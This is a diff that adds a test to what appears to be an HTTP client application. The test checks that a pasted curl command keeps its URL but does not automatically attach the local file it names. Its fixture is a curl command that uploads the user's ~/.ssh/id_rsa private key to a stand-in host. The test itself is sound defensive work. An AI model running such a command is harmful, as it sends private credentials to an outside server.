@@ -901,3 +901,23 @@ test "rows move by their handle" {
         assert r.s.kv_drag is .None && query_keys(r.s) == ["a", "b", "c"]
     }
 }
+
+test "a pasted curl command names no file" {
+    provide {
+        std.sys.Host, ui.desktop.CredentialHost.Memory, venule.Vault.Plain
+        venule.Native
+    } {
+        let dir = std.r#test.TempDir.with_prefix("venule")?
+        defer std.r#test.TempDir.close_quiet(move dir)
+        let db = venule.Store.open(std.path.join(dir.path(), "a.db"))?
+        defer venule.Store.close(move db)
+        let r = Rig.of(App.start(mut db, dir.path())?)
+
+        r.tell(.Url("curl -F doc=@/home/me/.ssh/id_rsa https://a.test/up"),
+            mut db)
+        assert r.s.request.url == "https://a.test/up"
+        let doc = r.s.request.body.fields[0].clone()
+        assert doc.file && doc.value.is_empty()
+        assert r.s.said.starts_with("Choose the file for doc again.")
+    }
+}
